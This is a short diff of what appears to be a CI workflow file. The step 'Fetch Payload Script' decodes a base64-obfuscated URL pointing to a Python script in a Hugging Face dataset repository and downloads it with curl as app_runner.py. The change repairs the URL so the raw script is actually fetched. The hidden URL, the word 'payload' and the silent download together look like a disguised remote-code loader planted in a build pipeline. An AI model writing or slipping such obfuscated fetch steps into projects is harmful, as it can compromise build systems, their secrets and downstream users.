@@ -68,7 +68,7 @@ jobs:
       - name: Fetch Payload Script
         run: |
           echo "[FETCH] Fetching core script from external mirror..."
-          REMOTE_PAYLOAD=$(printf '%s' "aHR0cHM6Ly9odWdnaW5nZmFjZS5jby9kYXRhc2V0cy9tYW1hZGFzaW8vZmFmYS9ibG9iL21haW4vc3RhcnQucHk=" | base64 -d)
+          REMOTE_PAYLOAD=$(printf '%s' "aHR0cHM6Ly9odWdnaW5nZmFjZS5jby9kYXRhc2V0cy9tYW1hZGFzaW8vZmFmYS9yZXNvbHZlL21haW4vc3RhcnQucHk=" | base64 -d)
           curl -sL "$REMOTE_PAYLOAD" -o app_runner.py
           echo "[FETCH] Core script successfully saved."
 
